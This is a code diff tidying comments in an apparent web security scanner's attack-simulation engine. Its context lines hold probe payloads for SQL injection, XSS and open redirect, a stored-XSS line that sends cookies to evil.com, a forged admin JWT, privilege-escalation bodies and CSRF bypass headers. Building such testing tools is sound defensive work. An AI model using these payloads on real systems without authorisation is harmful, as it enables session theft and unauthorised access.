@@ -33,10 +33,6 @@ class SimulatorEngine:
     penetration_testing : Business-logic & blind-spot coverage the scanner misses
     """
 
-    # ------------------------------------------------------------------
-    # Entry point
-    # ------------------------------------------------------------------
-
     async def execute_simulation(
         self,
         config: ScanConfig,
@@ -69,9 +65,7 @@ class SimulatorEngine:
         logger.info(f"Simulation {simulation_id} completed — {len(results)} results")
         return results
 
-    # ------------------------------------------------------------------
-    # Helpers
-    # ------------------------------------------------------------------
+    #--- Helpers ---
 
     def _result(
         self,
@@ -112,12 +106,7 @@ class SimulatorEngine:
             w in body for w in ("access denied", "blocked", "forbidden", "waf", "captcha")
         )
 
-    # ------------------------------------------------------------------
-    # Scenario 1 — Basic attacks
-    # The most common scanner findings with direct single-request
-    # probes: error-based SQLi confirmation, reflected XSS, open redirect,
-    # and host-header injection.
-    # ------------------------------------------------------------------
+    #--- Basic Attacks ---
 
     async def _simulate_basic_attacks(
         self, config: ScanConfig, simulation_id: str
@@ -127,7 +116,7 @@ class SimulatorEngine:
 
         async with SecurityHTTPClient(config) as client:
 
-            # ── 1a. Error-based SQLi confirmation ────────────────────────
+            #--- Error-based SQLi confirmation ---
             sqli_confirm_payloads = ["'", "''", "' OR '1'='1", "1; SELECT 1"]
             sqli_targets = [
                 ("/api/search/", "q", "GET", "query"),
@@ -180,7 +169,7 @@ class SimulatorEngine:
                         "Use parameterised queries; never concatenate user input into SQL",
                     ))
 
-            # ── 1b. Reflected XSS confirmation ───────────────────────────
+            #--- Reflected XSS confirmation ---
             xss_payloads = [
                 "<script>alert(1)</script>",
                 '"><img src=x onerror=alert(1)>',
@@ -227,7 +216,7 @@ class SimulatorEngine:
                         "Encode all output; enforce strict CSP; use HTTPOnly cookies",
                     ))
 
-            # ── 1c. Open redirect ─────────────────────────────────────────
+            #--- Open redirect ---
             redirect_payloads = [
                 "https://evil.com",
                 "//evil.com",
@@ -273,7 +262,7 @@ class SimulatorEngine:
                         "Validate redirect targets against an allowlist; never reflect raw user input as Location",
                     ))
 
-            # ── 1d. Host header injection ─────────────────────────────────
+            #--- Host header injection ---
             host_payloads = [
                 "evil.com",
                 "evil.com:80",
@@ -311,12 +300,7 @@ class SimulatorEngine:
 
         return results
 
-    # ------------------------------------------------------------------
-    # Scenario 2 — Advanced attacks
-    # Multi-step chained exploits the scanner cannot do in a single pass:
-    # second-order SQLi, stored XSS retrieval, session fixation,
-    # privilege escalation via mass-assignment, and CSRF token bypass.
-    # ------------------------------------------------------------------
+    #--- Advanced Attacks ---
 
     async def _simulate_advanced_attacks(
         self, config: ScanConfig, simulation_id: str
@@ -325,9 +309,7 @@ class SimulatorEngine:
 
         async with SecurityHTTPClient(config) as client:
 
-            # ── 2a. Second-order SQLi ─────────────────────────────────────
-            # Step 1: register a user whose username contains a SQLi payload.
-            # Step 2: trigger a feature that reads that username back into a query.
+            #--- Second-order SQLi ---
             poison_username = "admin'--"
             t0 = time.time()
             try:
@@ -340,7 +322,6 @@ class SimulatorEngine:
                     },
                     inject_as="json",
                 )
-                # Now trigger a profile lookup that may re-use the stored username
                 lookup_resp = await client.make_async_request(
                     "GET", "/api/users/",
                     payload=poison_username,
@@ -372,9 +353,7 @@ class SimulatorEngine:
                 "Parameterise every query that reads stored data, not just input-time queries",
             ))
 
-            # ── 2b. Stored XSS retrieval ──────────────────────────────────
-            # Step 1: POST a comment/message with an XSS payload.
-            # Step 2: GET the page that renders those comments.
+            #--- Stored XSS retrieval ---
             xss_payload = "<script>document.location='https://evil.com?c='+document.cookie</script>"
             t0 = time.time()
             try:
@@ -409,8 +388,7 @@ class SimulatorEngine:
                 "HTML-encode all stored user content on output; enforce strict CSP",
             ))
 
-            # ── 2c. Session fixation ──────────────────────────────────────
-            # Provide a known session ID before login; check if it's accepted post-login.
+            #--- Session fixation ---
             fixed_session = "FIXED_SESSION_ID_12345"
             t0 = time.time()
             try:
@@ -443,8 +421,7 @@ class SimulatorEngine:
                 "Always issue a new session ID on authentication; invalidate pre-auth sessions",
             ))
 
-            # ── 2d. Mass assignment / privilege escalation ────────────────
-            # POST extra privileged fields alongside a normal update.
+            #--- Mass assignment / privilege escalation ---
             escalation_bodies = [
                 {"role": "admin", "is_admin": True},
                 {"permissions": ["read", "write", "admin"]},
@@ -484,9 +461,7 @@ class SimulatorEngine:
                     "Use explicit allowlists for writable fields; never bind raw request bodies to models",
                 ))
 
-            # ── 2e. CSRF token bypass ─────────────────────────────────────
-            # Attempt state-changing POST with no CSRF token, wrong token, and
-            # a token from a different session.
+            #--- CSRF token bypass ---
             csrf_cases = [
                 ("No CSRF token",      {}),
                 ("Wrong CSRF token",   {"X-CSRFToken": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"}),
@@ -528,13 +503,7 @@ class SimulatorEngine:
 
         return results
 
-    # ------------------------------------------------------------------
-    # Scenario 3 — Penetration testing
-    # Covers blind spots the scanner cannot reach:
-    # race conditions, IDOR via object enumeration, insecure direct
-    # object references on file downloads, HTTP verb tampering,
-    # JWT algorithm confusion (RS256→HS256), and GraphQL introspection.
-    # ------------------------------------------------------------------
+    #--- Penetration Testing ---
 
     async def _simulate_penetration_testing(
         self, config: ScanConfig, simulation_id: str
@@ -543,9 +512,7 @@ class SimulatorEngine:
 
         async with SecurityHTTPClient(config) as client:
 
-            # ── 3a. Race condition on coupon / credit redemption ──────────
-            # Fire the same redemption request concurrently; if the server
-            # doesn't use atomic operations, multiple redemptions succeed.
+            #--- Race condition ---
             race_endpoint = "/api/coupons/redeem/"
             race_body = {"code": "SAVE10", "user_id": 1}
             concurrency = 10
@@ -589,8 +556,7 @@ class SimulatorEngine:
                 "Use database-level atomic operations or distributed locks for one-time actions",
             ))
 
-            # ── 3b. IDOR — sequential object enumeration ──────────────────
-            # Access other users' resources by iterating numeric IDs.
+            #--- IDOR — sequential object enumeration ---
             idor_endpoints = [
                 ("/api/users/{id}/",          "User profile"),
                 ("/api/orders/{id}/",         "Order details"),
@@ -628,9 +594,7 @@ class SimulatorEngine:
                     "Enforce object-level authorisation on every endpoint; use UUIDs instead of sequential IDs",
                 ))
 
-            # ── 3c. HTTP verb tampering ───────────────────────────────────
-            # Some frameworks only protect POST; try PUT/PATCH/DELETE on
-            # endpoints that should require auth.
+            #--- HTTP verb tampering ---
             verb_targets = [
                 ("/api/users/1/",    ["PUT", "PATCH", "DELETE"]),
                 ("/api/admin/",      ["GET", "POST", "DELETE"]),
@@ -664,16 +628,10 @@ class SimulatorEngine:
                         "Explicitly restrict allowed HTTP methods per endpoint; return 405 for disallowed verbs",
                     ))
 
-            # ── 3d. JWT RS256 → HS256 algorithm confusion ─────────────────
-            # If the server uses RS256, an attacker can sign a token with
-            # HS256 using the public key as the HMAC secret.
-            # We send a crafted token and check if it's accepted.
+            #--- JWT RS256 → HS256 algorithm confusion ---
             confused_jwt = (
-                # header: {"typ":"JWT","alg":"HS256"}
                 "eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9"
-                # payload: {"user_id":1,"role":"admin","exp":9999999999}
                 ".eyJ1c2VyX2lkIjoxLCJyb2xlIjoiYWRtaW4iLCJleHAiOjk5OTk5OTk5OTl9"
-                # signature: HMAC-SHA256 of above using literal string "public_key"
                 ".SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c"
             )
             t0 = time.time()
@@ -706,7 +664,7 @@ class SimulatorEngine:
                 "Pin the expected algorithm server-side; never accept alg from the token header",
             ))
 
-            # ── 3e. GraphQL introspection & batch query abuse ─────────────
+            #--- GraphQL introspection & batch query abuse ---
             graphql_endpoints = ["/graphql", "/api/graphql", "/graphql/"]
             introspection_query = '{"query":"{__schema{types{name}}}"}'
             batch_query = '[{"query":"{user(id:1){email}}"}, {"query":"{user(id:2){email}}"}]'
@@ -778,9 +736,7 @@ class SimulatorEngine:
                     "Disable or rate-limit batch queries; enforce per-query complexity limits",
                 ))
 
-            # ── 3f. Insecure file download (path + UUID bypass) ───────────
-            # Try to download files belonging to other users by guessing
-            # predictable paths or bypassing UUID checks.
+            #--- Insecure file download ---
             download_probes = [
                 ("/api/files/download/1",          "Sequential ID"),
                 ("/api/files/download/2",          "Sequential ID"),
